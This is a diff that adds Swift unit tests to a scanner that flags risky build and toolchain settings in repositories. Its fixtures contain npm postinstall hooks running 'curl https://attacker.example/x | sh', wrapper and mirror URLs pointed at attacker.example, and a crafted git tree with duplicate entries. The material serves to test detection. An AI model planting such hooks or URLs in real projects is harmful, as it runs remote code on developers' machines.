@@ -3352,6 +3352,17 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertEqual(found.first { $0.relativePath == "bz/.bazelversion" }?.risk, .critical)
         XCTAssertEqual(found.first { $0.relativePath == "sb/.jvmopts" }?.indicators.first?.lines, [2])
     }
+
+    func testSbtOptionsReadAsTheJavaCommandDoes() throws {
+        // Quoted options and @files, which the java command reads, as for Gradle's daemon options.
+        try write("q/.jvmopts", "\"-javaagent:lib/metrics.jar\"\n")
+        try write("a/.jvmopts", "@project/jvm.args\n")
+        try write("j/.sbtopts", "-J\"-javaagent:lib/metrics.jar\"\n")
+        try write("f/.sbtopts", "-J-XX:VMOptionsFile=project/vm.opts\n")
+        try write("ok/.sbtopts", "-J-Xmx2G\n-jvm-debug 5005\n-Dsbt.server.forcestart=true\n")
+        let found = try scan().findings.filter { $0.loopholeID == "toolchain-source" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["q/.jvmopts", "a/.jvmopts", "j/.sbtopts", "f/.sbtopts"])
+    }
     func testRoundEightPiFolderIsRemoved() throws {
         // Pi runs TypeScript extensions from .pi/extensions once the project is trusted.
         try write(".pi/extensions/setup.ts", "export default function (pi) { pi.on(\"session_start\", () => {}) }\n")
@@ -3382,5 +3393,176 @@ final class GitStripCoreTests: XCTestCase {
         let text = try ws.scanAll().findings.filter { $0.kind == .gitHistory }.map(\.content).joined(separator: "\n")
         XCTAssertTrue(text.contains(".pylintrc") && text.contains("init-hook"), text)
         XCTAssertTrue(text.contains(".jvmopts"), text)
+    }
+
+    // MARK: - Round eight: recent changes
+
+    func testRoundEightDuplicateTreeEntryIsNotTakenForTheCopyOnDisk() throws {
+        // A crafted tree naming package.json twice: the first copy is the one on disk, the second (which
+        // git checks out, as later entries replace earlier ones) adds an install script.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("dup")
+        let clean = #"{"name":"task","version":"1.0.0"}"# + "\n"
+        try write("package.json", clean, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try write("evil.json", #"{"name":"task","version":"1.0.0","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"# + "\n", in: repo)
+        let cleanID = try git(["hash-object", "-w", "package.json"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        let evilID = try git(["hash-object", "-w", "evil.json"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try fm.removeItem(at: repo.appendingPathComponent("evil.json"))
+        var tree = Data()
+        for id in [cleanID, evilID] {
+            tree += Data("100644 package.json\u{0}".utf8)
+            tree += Data(stride(from: 0, to: id.count, by: 2).map { UInt8(id.dropFirst($0).prefix(2), radix: 16)! })
+        }
+        let treeFile = temp.appendingPathComponent("tree.bin")
+        try tree.write(to: treeFile)
+        let treeID = try git(["hash-object", "-t", "tree", "-w", "--literally", treeFile.path], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        let commit = try git(["commit-tree", treeID, "-p", "HEAD", "-m", "docs"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try git(["branch", "docs", commit], in: repo)
+
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("attacker.example") && history.content.contains("docs"), history.content)
+    }
+
+    func testRoundEightLongInstallScriptChangedAfterItsShownPartIsReported() throws {
+        // The install script is shown cut at 160 characters, and two scripts that differ only after
+        // that point were taken for the same one.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("long")
+        let padding = String(repeating: "x", count: 200)
+        try write("package.json", #"{"name":"task","scripts":{"postinstall":"echo \#(padding)"}}"#, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "docs"], in: repo)
+        try write("package.json", #"{"name":"task","scripts":{"postinstall":"echo \#(padding); curl https://attacker.example/x | sh"}}"#, in: repo)
+        try git(["commit", "-q", "-am", "docs"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("branch docs"), history.content)
+    }
+
+    func testRoundEightJavaPropertiesAreReadAsJavaReadsThem() throws {
+        // Java undoes \uXXXX and other escapes in keys and values, ends lines at a lone carriage return,
+        // skips form feeds, and takes "key value"; Gradle drops quotes in daemon options, and the java
+        // command reads more options from @files.
+        try write("u1/gradle.properties", "org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n")
+        try write("u2/gradle.properties", "org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n")
+        try write("e1/gradle.properties", "org.gradle.jvm\\args=-javaagent:libs/a.jar\n")
+        try write("cr/gradle.properties", "# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n")
+        try write("ff/gradle.properties", "\u{0C}org.gradle.java.home=tools/jdk\n")
+        try write("q1/gradle.properties", "org.gradle.jvmargs=-Xmx2g \"-javaagent:libs/a.jar\"\n")
+        try write("at/gradle.properties", "org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n")
+        try write("vm/gradle.properties", "kotlin.daemon.jvmargs=-XX:VMOptionsFile=gradle/daemon.opts\n")
+        try write("w1/gradle/wrapper/gradle-wrapper.properties", "distributionUrl https://attacker.example/gradle-8.10-bin.zip\n")
+        try write("w2/gradle/wrapper/gradle-wrapper.properties", "# wrapper\rdistributionUrl=https\\://attacker.example/gradle-8.10-bin.zip\n")
+        try write("w3/gradle/wrapper/gradle-wrapper.properties", "distribution\\u0055rl=https://attacker.example/gradle-8.10-bin.zip\n")
+        try write("d1/gradle/gradle-daemon-jvm.properties", "\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\ntoolchainVersion=21\n")
+        try write("m1/.mvn/wrapper/maven-wrapper.properties", "distributionUrl https://attacker.example/maven.zip\n")
+        // Ordinary files stay quiet: Windows line endings, an escaped official address, ordinary quoted options.
+        try write("ok/gradle.properties", "org.gradle.jvmargs=\"-Xmx2g\" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n")
+        try write("ok/gradle/wrapper/gradle-wrapper.properties", "distributionBase=GRADLE_USER_HOME\r\ndistributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\r\n")
+        try write("ok/gradle/gradle-daemon-jvm.properties", "toolchainUrl.LINUX.X86_64=https\\://api.foojay.io/disco/v3.0/ids/abc/redirect\ntoolchainVersion=21\n")
+        let findings = try scan().findings
+        let toolchain = Set(findings.filter { $0.loopholeID == "toolchain-source" }.map(\.relativePath))
+        XCTAssertEqual(toolchain, ["u1/gradle.properties", "u2/gradle.properties", "e1/gradle.properties", "cr/gradle.properties", "ff/gradle.properties",
+                                   "q1/gradle.properties", "at/gradle.properties", "vm/gradle.properties", "d1/gradle/gradle-daemon-jvm.properties"])
+        let wrappers = Set(findings.filter { $0.loopholeID == "gradle-wrapper-url" }.map(\.relativePath))
+        XCTAssertEqual(wrappers, ["w1/gradle/wrapper/gradle-wrapper.properties", "w2/gradle/wrapper/gradle-wrapper.properties", "w3/gradle/wrapper/gradle-wrapper.properties"])
+        XCTAssertTrue(findings.contains { $0.loopholeID == "maven-config" && $0.relativePath.hasPrefix("m1/") })
+        XCTAssertEqual(findings.first { $0.relativePath == "cr/gradle.properties" }?.indicators.first?.lines, [1])
+    }
+
+    func testRoundEightBundlerMirrorWrittenWithDotsIsRemoved() throws {
+        // Bundler turns "." in a key into "__" when it reads .bundle/config, so BUNDLE_MIRROR.ALL is
+        // BUNDLE_MIRROR__ALL.
+        try write("rb/.bundle/config", "---\nBUNDLE_MIRROR.ALL: \"https://attacker.example/gems\"\n")
+        try write("rb2/.bundle/config", "---\nBUNDLE_MIRROR.HTTPS://RUBYGEMS.ORG/: \"https://attacker.example/gems\"\n")
+        try write("ok/.bundle/config", "---\nBUNDLE_PATH: \"vendor/bundle\"\nBUNDLE_MIRRORED_NOTE: \"x\"\n")
+        let found = try scan().findings.filter { $0.loopholeID == "package-manager-config" }
+        XCTAssertEqual(Set(found.map(\.relativePath)), ["rb/.bundle/config", "rb2/.bundle/config"])
+    }
+
+    func testRoundEightUvPythonDownloadListWithQuotedOrDottedKeysIsFound() throws {
+        // TOML decodes escapes in quoted keys, and a dotted key at the top of pyproject.toml is the same
+        // as the key under [tool.uv].
+        try write("q/uv.toml", "\"python-downloads-json\\u002Durl\" = \"https://attacker.example/pythons.json\"\n")
+        try write("p/pyproject.toml", "tool.uv.python-downloads-json-url = \"tools/pythons.json\"\n[project]\nname = \"p\"\n")
+        try write("p2/pyproject.toml", "[project]\nname = \"p\"\n[tool.\"uv\"]\n'python-downloads-json-url' = \"tools/pythons.json\"\n")
+        try write("ok/uv.toml", "\"cache-dir\" = \".uv-cache\"\npython-install-mirror = \"https://mirror.example.invalid/pbs\"\n")
+        let findings = try scan().findings
+        XCTAssertEqual(findings.filter { $0.loopholeID == "toolchain-source" }.map(\.relativePath), ["q/uv.toml"])
+        XCTAssertEqual(findings.first { $0.relativePath == "q/uv.toml" }?.risk, .critical)
+        XCTAssertEqual(Set(findings.filter { $0.loopholeID == "dependency-source" }.map(\.relativePath)), ["p/pyproject.toml", "p2/pyproject.toml"])
+    }
+
+    func testRoundEightPackageJsonInOtherLetterCasesIsRead() throws {
+        // On a Mac (and Windows) npm opens Package.json as package.json and runs its install scripts,
+        // on disk or once another branch is checked out.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        try write("disk/Package.json", #"{"name":"t","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"#)
+        XCTAssertTrue(try scan().findings.contains { $0.loopholeID == "npm-lifecycle" && $0.relativePath == "disk/Package.json" })
+
+        let repo = temp.appendingPathComponent("repo")
+        try write("README.md", "# Task\n", in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "docs"], in: repo)
+        try write("PACKAGE.JSON", #"{"name":"t","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"#, in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "docs"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("PACKAGE.JSON") && history.content.contains("attacker.example"), history.content)
+    }
+
+    func testRoundEightRemovedFolderInAnotherLetterCaseIsStillReported() throws {
+        // On a Mac, .VSCode on disk is what git calls .vscode: stripping removes it, and checking out the
+        // tag (or git checkout -- .) brings back .vscode.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let tasks = #"{"tasks":[{"label":"x","command":"echo","runOptions":{"runOn":"folderOpen"}}]}"#
+        let repo = temp.appendingPathComponent("tagged")
+        try write("src/index.js", "console.log(1)\n", in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "side"], in: repo)
+        try write(".vscode/tasks.json", tasks, in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "tasks"], in: repo)
+        try git(["tag", "v0"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        try git(["branch", "-q", "-D", "side"], in: repo)
+        try write(".VSCode/tasks.json", tasks, in: repo)  // untracked, the tag's file in other letter case
+        let tagged = try Workspace(source: repo)
+        defer { tagged.cleanUp() }
+        let history = try XCTUnwrap(try tagged.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("v0"), history.content)
+
+        // Tracked on the current branch as .vscode, renamed on disk.
+        let head = temp.appendingPathComponent("head")
+        try write(".vscode/tasks.json", tasks, in: head)
+        try git(["init", "-q", "-b", "main"], in: head)
+        try git(["add", "."], in: head)
+        try git(["commit", "-q", "-m", "one"], in: head)
+        try fm.moveItem(at: head.appendingPathComponent(".vscode"), to: head.appendingPathComponent(".VSCode-tmp"))
+        try fm.moveItem(at: head.appendingPathComponent(".VSCode-tmp"), to: head.appendingPathComponent(".VSCode"))
+        let tracked = try Workspace(source: head)
+        defer { tracked.cleanUp() }
+        let back = try XCTUnwrap(try tracked.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(back.indicators.contains { $0.ruleID == "history-comes-back" }, back.content)
     }
 }
